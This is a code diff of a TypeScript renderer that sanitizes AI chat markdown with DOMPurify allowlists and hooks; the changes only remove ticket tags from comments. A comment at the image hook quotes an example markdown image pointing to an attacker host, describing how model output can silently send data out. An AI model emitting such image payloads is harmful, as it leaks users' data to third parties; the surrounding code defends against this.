@@ -1,5 +1,5 @@
 /**
- * R-163 T1：AI 正文唯一渲染链路 —— markdown-it → DOMPurify 白名单净化 → v-html
+ * AI 正文唯一渲染链路 —— markdown-it → DOMPurify 白名单净化 → v-html
  * （决策卡 §三.1/§三.3，XSS 口径变更的安全面仅限本链路；FormRenderer 永不 v-html 不变）。
  *
  * - 合规四件套（锁定）：markdown-it@15.0.0 / dompurify@3.4.14 / highlight.js@11.11.1 / mermaid@11.16.1
@@ -8,9 +8,9 @@
  *   blockquote/em/strong/del/a/hr/br/img；span 仅 class="hljs-*"（tip 气泡/箭头按标记类整条放行）、
  *   code 仅 class="language-*"（+hljs）；
  *   figure/figcaption/button（代码块图容器，button 仅 type="button"）、div 仅表格双区 wrapper
- *   （R-165 S5a：md-table-wrap / md-table-hd / md-table-bd 三区 + md-table-hdscroll /
+ *   （md-table-wrap / md-table-hd / md-table-bd 三区 + md-table-hdscroll /
  *   md-table-gutter 两格，见 RENDER_MARKER_CLASSES）；
- *   svg/path/rect/polyline 仅复制图标钮的自绘图标（R-165 S5a，属性收窄为几何集合）；
+ *   svg/path/rect/polyline 仅复制图标钮的自绘图标（属性收窄为几何集合）；
  *   mermaid 输出 SVG 走独立 SVG profile 净化。属性仅 a.href
  *   （DOMPurify 默认协议过滤）/class/src/alt 与图标几何集合；禁 style / on* 事件 / iframe / script / 表单控件。
  * - 流式策略（§三.2 + m1）：hljs 高亮 memo（已完成围栏不重解析高亮 = 块级 memo 的落点）；
@@ -119,10 +119,10 @@ export const MERMAID_MAX_EDGES = 300
 export const MERMAID_CACHE_MAX = 64
 
 /** DOMPurify 白名单（§三.3）。span 仅限 class="hljs-*"（下方 hook 收窄）；
- *  R-163B G4：figure/figcaption/button 为代码块图容器（button 仅 type="button"，hook 强制）；
- *  R-163D D1 → R-165 S5a：div 为表格双区 wrapper（三区标记类，渲染层生成，hook 收窄）；
- *  R-165 S5a：svg/path/rect/polyline 仅承载复制图标钮的自绘图标（几何属性白名单）。
- *  L-86：`s`（markdown-it 的 `~~x~~` 产物）与 `del` 同级 —— 无属性、纯表现型元素，
+ *  figure/figcaption/button 为代码块图容器（button 仅 type="button"，hook 强制）；
+ *  div 为表格双区 wrapper（三区标记类，渲染层生成，hook 收窄）；
+ *  svg/path/rect/polyline 仅承载复制图标钮的自绘图标（几何属性白名单）。
+ *  `s`（markdown-it 的 `~~x~~` 产物）与 `del` 同级 —— 无属性、纯表现型元素，
  *  缺失时消毒只剥元素留文字（页面静默降级成纯文本）。 */
 const ALLOWED_TAGS = [
   'p', 'h1', 'h2', 'h3', 'h4', 'h5', 'h6',
@@ -189,7 +189,7 @@ export function isExternalHref(href: string): boolean {
 }
 
 
-/** 表格双区三区标记类（R-165 S5a，渲染层 wrapTables 生成）——hook 只认这三个标记类，
+/** 表格双区三区标记类（渲染层 wrapTables 生成）——hook 只认这三个标记类，
  *  div 上随行的 Tailwind 工具类同 div 保留（表格版式全在工具类里，不能被净化剥掉）。
  *  表头行采用「flex 行 = 可横滚表头区（md-table-hdscroll）+ 6px gutter 占位格（md-table-gutter）」
  *  ⇒ 两格同样必须是标记类，否则其工具类会被 hook 剥掉（版式塌）。 */
@@ -200,13 +200,13 @@ const TABLE_DIV_CLASSES = new Set([
   'md-table-gutter',
   'md-table-bd'
 ])
-/** R-165 S5c：`<code>`/`<pre>` 的排版工具类标记（渲染层注入，见 MD_CODE_INLINE_CLASS /
+/** `<code>`/`<pre>` 的排版工具类标记（渲染层注入，见 MD_CODE_INLINE_CLASS /
  *  MD_FENCE_PRE_CLASS）——hook 命中即整条保留（否则会被下面「只留 language- 与 hljs 前缀」的收窄剥掉）。
  *  注：class 属性在 span/code/pre/div 之外的标签上本就整条放行（仅这几类做收窄），
  *  故本扩展只把这三类拉到与 `p`/`h1` 等同的风险面，不引入新的放行类别。 */
 const CODE_PRE_MARKERS = new Set(['md-code', 'md-pre'])
-/** R-165 S5a：渲染层自产元素标记类合集（div 三区 + span 的 tip 气泡/箭头）；
- *  R-165 S5c：+ 代码块语言/库名两枚 span 标记 + code/pre 排版标记 ——
+/** 渲染层自产元素标记类合集（div 三区 + span 的 tip 气泡/箭头）；
+ *  + 代码块语言/库名两枚 span 标记 + code/pre 排版标记 ——
  *  命中标记类的元素其 class 属性整条保留（随行 Tailwind 工具类是版式唯一载体）。 */
 const RENDER_MARKER_CLASSES = new Set([
   ...TABLE_DIV_CLASSES,
@@ -256,7 +256,7 @@ function highlightCode(lang: string, code: string): string {
 
 /** 长文降级已收敛为**按条短路**（>10k 的这条消息关高亮/mermaid，结构照渲）；不再有任何粘滞开关。 */
 
-/* ---------- R-165 S5c：正文排版工具类（原 src/styles/ai-chat.css 的 .md-body / 表格 / figure.code 族
+/* ---------- 正文排版工具类（原 src/styles/ai-chat.css 的 .md-body / 表格 / figure.code 族
    逐值迁移；类串写在本 .ts 源码里 ⇒ 被 tailwind.config.js 的 content 扫到并编译进产物） ---------- */
 
 /**
@@ -347,7 +347,7 @@ function newFenceNonce(): string {
 }
 
 /**
- * R-165 S5c：把「渲染层吐工具类」装到实例上 —— 原 ai-chat.css 的正文排版族全部改由此处注入
+ * 把「渲染层吐工具类」装到实例上 —— 原 ai-chat.css 的正文排版族全部改由此处注入
  * （v-html 节点不带 scope，工具类挂在元素自身属性上 ⇒ 不再依赖全局样式表）。
  * 装两份实例（`md` / `mdDegraded`），降级路径的版式与常规路径逐字一致。
  */
@@ -435,7 +435,7 @@ let tailFenceFingerprint: string | null = null
 DOMPurify.addHook('afterSanitizeAttributes', (node) => {
   if (node.tagName === 'SPAN') {
     const cls = node.getAttribute('class') ?? ''
-    // R-165 S5a/S5c：tip 气泡/箭头、代码块语言名（lg）/ 高亮库名（hlib）三组渲染层自产 span
+    // tip 气泡/箭头、代码块语言名（lg）/ 高亮库名（hlib）三组渲染层自产 span
     // 整条保留（随行 Tailwind 工具类是版式唯一载体）；其余 span 仍只放行 hljs-*（收窄不变）。
     if (cls.split(/\s+/).some((c) => RENDER_MARKER_CLASSES.has(c))) {
       return
@@ -447,7 +447,7 @@ DOMPurify.addHook('afterSanitizeAttributes', (node) => {
   }
   if (node.tagName === 'CODE' || node.tagName === 'PRE') {
     const cls = node.getAttribute('class') ?? ''
-    // R-165 S5c：渲染层注入的 md-code / md-pre 标记命中即整条保留（Tailwind 排版类在里面）；
+    // 渲染层注入的 md-code / md-pre 标记命中即整条保留（Tailwind 排版类在里面）；
     // 其余仍只放行 language-* / hljs*（hljs 库自产）。
     if (cls.split(/\s+/).some((c) => RENDER_MARKER_CLASSES.has(c))) {
       return
@@ -458,19 +458,19 @@ DOMPurify.addHook('afterSanitizeAttributes', (node) => {
     )
   }
   if (node.tagName === 'DIV') {
-    // R-163D D1 → R-165 S5a：div 仅限表格双区 wrapper（markdown-it 正文渲染不产出其他 div）
+    // div 仅限表格双区 wrapper（markdown-it 正文渲染不产出其他 div）
     const cls = node.getAttribute('class') ?? ''
     if (!cls.split(/\s+/).some((c) => RENDER_MARKER_CLASSES.has(c))) {
       node.removeAttribute('class')
     }
   }
-  // R-163B G4：figure.code 复制按钮只允许 type="button"（禁表单控件混入）
+  // figure.code 复制按钮只允许 type="button"（禁表单控件混入）
   if (node.tagName === 'BUTTON') {
     if (node.getAttribute('type') !== 'button') {
       node.setAttribute('type', 'button')
     }
   }
-  // 防护批② B2-8：图片只认同源与 data:image/*（模型输出一句 ![](https://attacker/?d=…) 就能
+  // 图片只认同源与 data:image/*（模型输出一句 ![](https://attacker/?d=…) 就能
   // 让浏览器自动出网，无需用户点击 —— 这正是 MSRC 列的第一种外泄手法）。
   if (node.tagName === 'IMG') {
     const src = node.getAttribute('src') ?? ''
@@ -478,7 +478,7 @@ DOMPurify.addHook('afterSanitizeAttributes', (node) => {
       node.remove()
     }
   }
-  // 防护批② B2-8：外链一律 rel="noopener noreferrer nofollow"；站外 http(s) 另加 target 与可见标记。
+  // 外链一律 rel="noopener noreferrer nofollow"；站外 http(s) 另加 target 与可见标记。
   if (node.tagName === 'A') {
     node.setAttribute('rel', 'noopener noreferrer nofollow')
     const href = node.getAttribute('href') ?? ''
@@ -581,7 +581,7 @@ export function resetStreamDebounce(): void {
  *  （模型原生 HTML 的 `language-mermaid` 预块没有 key，不会进清单、也抢不走槽位）。 */
 const mermaidIndexRe = /<pre\b([^>]*)><code class="language-mermaid">([\s\S]*?)<\/code><\/pre>/g
 
-/* ---------- R-165 S5a：共享配方常量（demo v7.7 `.icbtn` / `.tip` / 6px 滚动条口径逐条照搬） ---------- */
+/* ---------- 共享配方常量（demo v7.7 `.icbtn` / `.tip` / 6px 滚动条口径逐条照搬） ---------- */
 
 /** tip 气泡（demo v7 `.tip`，黑底 + 居中 + `bottom calc(100%+7px)`）——AiPanel.vue 同源导入，
  *  避免「组件侧常量」与「渲染层注入 HTML」两处字面量漂移。 */
@@ -604,7 +604,7 @@ export const COPY_ICON_SVGS =
  *  v7 走 config plugin 的 addBase，本仓禁改 tailwind.config.js ⇒ 改任意变体类写在模板/渲染层类串里。 */
 export const SCROLLBAR_CLASS = '[&::-webkit-scrollbar]:w-[6px] [&::-webkit-scrollbar]:h-[6px] [&::-webkit-scrollbar-thumb]:rounded-full [&::-webkit-scrollbar-thumb]:bg-[#1f2328]/30 [&::-webkit-scrollbar-thumb:hover]:bg-[#1f2328]/50 [&::-webkit-scrollbar-track]:bg-transparent'
 
-/** 表格双区（R-165 S5a 双区骨架）：表头区不滚
+/** 表格双区（双区骨架）：表头区不滚
  *  （programmatic scrollLeft 由 JS 同步）+ 表体区**长表格族**限高内滚（6px 圆角滚动条只贴表体右缘）。
  *  表体限高用双约束 `min(480px,60vh)` —— 长表格族给高一档，矮窗口按视口收紧。
  *  两表同 `w-full table-fixed`（等分列宽 ⇒ 两表逐列对齐，`table-fixed` 的适用边界见 v7.6 口径登记：
@@ -659,7 +659,7 @@ function tableMinWidthClass(headHtml: string): string {
 }
 
 /**
- * R-163B G4 → R-165 S5a：围栏 → 代码块图容器（demo v7.7 :133-139）——figcaption（语言名 +
+ * 围栏 → 代码块图容器（demo v7.7 :133-139）——figcaption（语言名 +
  * highlight.js + **复制图标钮**）+ pre 内部横滚。闭合 mermaid 围栏除外（保留裸源码块，
  * 由 mermaid 卡接管）。复制钮由「文字钮」改 v7 图标钮（两枚同尺寸叠放 svg + tip 气泡，
  * 成功态换绿勾，见 COPY_ICON_BTN_CLASS）。
@@ -681,7 +681,7 @@ function wrapFenceFigures(html: string): string {
 }
 
 /**
- * R-163D D1 → R-165 S5a：表格双区 wrapper（v7.6/v7.7 修法，推翻 D1 的单容器方案）。
+ * 表格双区 wrapper（v7.6/v7.7 修法，推翻 D1 的单容器方案）。
  *
  * D1 把表头与表体放在同一个 `overflow-auto` 容器里 ⇒ 竖滚动条沿容器整个视口从头画到尾，
  * 视觉上「穿过」表头（`sticky` 只改绘制位置，改不了滚动条的归属与跨度）。S5a 按终裁把表头
@@ -795,11 +795,11 @@ function claimDegradeNotice(blockKey?: string): string | null {
 /**
  * AI 正文渲染唯一入口。`streaming` = 该正文块仍处流式（未闭合围栏按纯文本、不进 mermaid）。
  * 结果已 DOMPurify 净化，调用方直接 v-html。
- * 闭合 mermaid 围栏：**保留** `language-mermaid` 源码块（= 渲染失败时的兜底源码；R-165 S5b 起
+ * 闭合 mermaid 围栏：**保留** `language-mermaid` 源码块（= 渲染失败时的兜底源码；
  * 渲染成功时整块被 mermaid 卡替换，卡内「源码」态展示同一份源码），
  * 同时在返回值的 mermaid 列表登记源码——组件异步渲染 SVG 成功后替换为 mermaid 卡。
  *
- * R-165 S5a：非 mermaid 围栏包成 `figure.code`（figcaption 带复制**图标**钮 + tip 气泡）；
+ * 非 mermaid 围栏包成 `figure.code`（figcaption 带复制**图标**钮 + tip 气泡）；
  * 表格包成双区 wrapper（表头不滚 / 表体 320px 内滚）。两处都在**净化前**改写，
  * 产物一律经白名单（新增 svg 图标与表格区标记类已登记在 ALLOWED_TAGS / RENDER_MARKER_CLASSES）。
  *
